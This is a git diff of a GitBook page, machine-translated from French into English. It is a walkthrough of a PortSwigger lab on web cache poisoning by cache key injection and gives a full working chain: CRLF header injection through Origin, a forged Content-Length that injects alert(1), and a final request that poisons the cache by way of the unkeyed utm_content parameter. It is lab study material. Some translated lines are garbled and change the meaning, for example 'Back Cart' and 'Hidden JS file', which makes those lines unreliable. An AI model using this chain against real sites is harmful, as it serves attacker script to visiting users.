@@ -1,16 +1,35 @@
 ---
+description: >-
+  Injection Into the Cache Key notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: face-woozy
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Injection Into the Cache Key
 
-# Injection dans la clé de cache
-
-### Cache key injection
+### Cache Key Injection
 
 {% embed url="https://portswigger.net/web-security/web-cache-poisoning/exploiting-implementation-flaws/lab-web-cache-poisoning-cache-key-injection" %}
 
-### Injection dans la clé de cache
+### Injection Into the Cache Key
 
-Nous devons combiner plusieurs failles (dont **cache key injection**) pour faire exécuter **`alert(1)`** dans le navigateur de la victime. Le lab impose l’usage de l’en-tête **`Pragma: x-get-cache-key`**.
+We need to combine multiple faults (including **cache key injection**) to execute **`alert(1)`** in the victim's browser. The lab requires the use of the header **`Pragma: x-get-cache-key`**.
 
 <figure><img src="../../.gitbook/assets/{BB8AEC0B-2845-4707-92E0-E0EC29FFBE3A}.png" alt=""><figcaption></figcaption></figure>
 
@@ -18,16 +37,16 @@ Nous devons combiner plusieurs failles (dont **cache key injection**) pour faire
 
 1\) Comportement du login
 
-* Nous avons un panneau de connexion.
-* Après login, nous sommes redirigés vers **`/login/?lang=en`**.
-* Une cookie de session est ensuite définie.
+* We have a connection panel.
+* After login, we are redirected to **`/login/?lang=en`**.
+* A session cookie is then set.
 
 <figure><img src="../../.gitbook/assets/{CFDA343D-18D9-4A4E-B201-AD2D2F448C34}.png" alt=""><figcaption></figcaption></figure>
 
-2\) Réflexion du paramètre `lang`
+2\) Reflection of the `lang` parameter
 
-* Notre entrée apparaît dans la réponse via `lang` :
-  * Exemple : **`/login/?lang=HELLLOOOO`**
+* Our entry appears in the answer via `lang`:
+* Example: **`/login/?lang=HELLLOOOO`**
 
 ```bash
 /login/?lang=HELLLOOOO
@@ -35,51 +54,51 @@ Nous devons combiner plusieurs failles (dont **cache key injection**) pour faire
 
 <figure><img src="../../.gitbook/assets/{17906ACC-07FB-404C-A3F6-42BF0D0407C6}.png" alt=""><figcaption></figcaption></figure>
 
-Si nous mettons des balises HTML (ex: `<h1>`), **ça ne s’exécute pas** : il y a de l’**HTML encoding**.
+If we put HTML tags (e.g. `<h1>`), **it doesn't run**: there is HTML encoding**.
 
 <figure><img src="../../.gitbook/assets/{475BC26C-7E37-43FF-99FE-E6EA7448F512}.png" alt=""><figcaption></figcaption></figure>
 
-#### Point d’entrée exploitable
+#### Operational Point of Entry
 
-Fichier JS cacheable : `localize.js`
+Hidden JS file: `localize.js`
 
 ```bash
-/js/localize.js?lang=en&cors=0 
+/js/localize.js?lang=en&cors=0
 ```
 
-Nous remarquons un script en arrière-plan :
+We notice a script in the background:
 
-* **`/js/localize.js?lang=en&cors=0`**
-* Réponse observée :
-  * `document.cookie = 'lang=en';`
+* **`/js/localize.js?lang=en&CORS=0`**
+* Answer observed:
+* `document.cookie = 'lang=en';`
 
-Si nous changeons `lang`, la valeur est reflétée :
+If we change `lang`, the value is reflected:
 
-* **`/js/localize.js?lang=hello&cors=0`** → le `hello` apparaît dans la réponse.
+* **`/js/localize.js?lang=hello&CORS=0`** → `hello` appears in the answer.
 
 <figure><img src="../../.gitbook/assets/{7FB44CFC-718B-41C9-8590-00A0B2841462}.png" alt=""><figcaption></figcaption></figure>
 
-### Observation de la clé de cache
+### Observation of the Cache Key
 
-Nous ajoutons :
+We add:
 
 ```http
 Pragma: x-get-cache-key
 ```
 
-Et nous récupérons la clé :
+And we get the key:
 
 * `X-Cache-Key: /js/localize.js?lang=en&cors=0$$`
 
 <figure><img src="../../.gitbook/assets/{3354A351-D591-4D44-A0AB-4E95DDDAF7FA}.png" alt=""><figcaption></figcaption></figure>
 
-Nous constatons que `cors` influence la clé, et qu’en jouant sur **Origin** + `cors`, nous pouvons faire varier ce qui entre dans la cache.
+We find that `CORS` influences the key, and that when playing **Origin** + `CORS`, we can make vary what enters the cache.
 
 <figure><img src="../../.gitbook/assets/{6FB2F228-2C46-4DA5-81D4-9D3AF46409A0}.png" alt=""><figcaption></figcaption></figure>
 
-### Injection d’en-têtes via retour chariot
+### Injection of Headers via Back Cart
 
-Nous utilisons l’injection CRLF :
+We use CRLF injection:
 
 * `%0d%0a`
 
@@ -89,29 +108,29 @@ man ascii
 
 <figure><img src="../../.gitbook/assets/image (3098).png" alt=""><figcaption></figcaption></figure>
 
-#### 1) Test : injection de cookie
+#### 1) Test : Injection De Cookie
 
-Nous envoyons :
+We send:
 
 * `Origin: hello%0d%0aSet-Cookie:%20csrfKey=a`
 
-Résultat : la cookie est bien interprétée côté réponse.
+Result: the cookie is well interpreted on the answer side.
 
 <figure><img src="../../.gitbook/assets/{51717951-1BA3-466A-849A-AE795F6B5783}.png" alt=""><figcaption></figcaption></figure>
 
-#### Injection de JavaScript en manipulant `Content-Length`
+#### Injection De JavaScript En Manipulant `Content-Length`
 
-Nous tentons ensuite d’injecter du contenu dans la réponse avec :
+We then try to inject content into the response with:
 
 * `Origin: x%0d%0aContent-Length:%208%0d%0a%0d%0aalert(1)$$$$`
 
-Dans la réponse, nous retrouvons **`alert(1)`**.
+In the answer, we find **`alert(1)`**.
 
 <figure><img src="../../.gitbook/assets/{66177E98-484A-472A-B58B-FADF52A67773}.png" alt=""><figcaption></figcaption></figure>
 
-#### Construire la réponse cacheable ciblée
+#### Build Targeted Hidden Response
 
-Pour que le serveur stocke cette version (avec `alert(1)`), la **cache key** doit correspondre à une forme qui inclut notre `Origin` injecté, par exemple :
+For the server to store this version (with `alert(1)`), the **cache key** must match a form that includes our injected `Origin`, for example:
 
 {% code overflow="wrap" %}
 ```http
@@ -121,15 +140,15 @@ X-Cache-Key: /js/localize.js?lang=hello&cors=1$$origin=hello%0d%0aContent-Length
 
 <figure><img src="../../.gitbook/assets/{CE27C2CE-0BCC-4773-80C4-D26191AFA5A1}.png" alt=""><figcaption></figcaption></figure>
 
-#### Déclenchement côté victime via un paramètre ignoré
+#### Offset on the Victim Side via an Ignored Parameter
 
-Nous cherchons un paramètre ignoré par la cache (trouvé avec Param Miner) :
+We look for a parameter ignored by the cache (found with Param Miner):
 
 * **`utm_content`**
 
-Nous réutilisons la cache key et nous plaçons le payload dans `utm_content` afin de faire servir la ressource empoisonnée tout en visitant `lang=en`.
+We re-use the key cache and place the payload in `utm_content` to serve the poisoned resource while visiting `lang=en`.
 
-Requête finale (telle que nous l’avons utilisée) :
+Final Request (as we used):
 
 {% code overflow="wrap" %}
 ```bash
@@ -139,6 +158,6 @@ GET /login?lang=en?utm_content=x%26cors=1%26x=1$$origin=x%250d%250aContent-Lengt
 
 <figure><img src="../../.gitbook/assets/{8B884C36-3E90-4DDF-8249-3CA7DAAFB044}.png" alt=""><figcaption></figcaption></figure>
 
-Quand la victime ouvre la page en **`/login/?lang=en`** (via la redirection), le contenu empoisonné est servi depuis la cache, et **`alert(1)`** s’exécute.
+When the victim opens the page in **`/login/?lang=en`** (via redirection), the poisoned content is served from the cache, and **`alert(1)`** runs.
 
 <figure><img src="../../.gitbook/assets/{C2D5999F-6555-4179-B883-EC42FECE47B3}.png" alt=""><figcaption></figcaption></figure>
